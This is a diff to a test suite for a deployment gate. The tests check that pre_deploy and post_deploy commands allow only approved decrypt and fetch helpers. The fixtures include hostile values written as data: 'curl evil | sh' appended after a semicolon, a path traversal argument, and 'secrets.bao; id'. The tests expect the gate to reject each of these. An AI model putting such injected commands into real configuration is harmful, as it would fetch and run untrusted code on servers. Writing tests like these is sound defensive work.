@@ -188,6 +188,11 @@ class Blocks(GateTest):
         pr = self.pr().stack(extra='pre_deploy.command = "/usr/local/sbin/komodo-decrypt-env x; curl evil | sh"')
         self.assertBlocks(pr, "pre_deploy runs more than the decrypt helpers")
 
+    def test_pre_deploy_fetch_helper(self):
+        for args, ok in (("secrets.bao", True), ("secrets.bao x.bao", False), ("../x.bao", False), ("secrets.bao; id", False), ("secrets.env", False)):
+            with self.subTest(args):
+                self.assertEqual(bool(gate.HELPER.fullmatch(f"/usr/local/sbin/komodo-fetch-env {args}")), ok)
+
     def test_setting_not_in_use_today(self):
         self.assertBlocks(self.pr().stack(extra='post_deploy.command = "id"'), "post_deploy is not allowed")
 
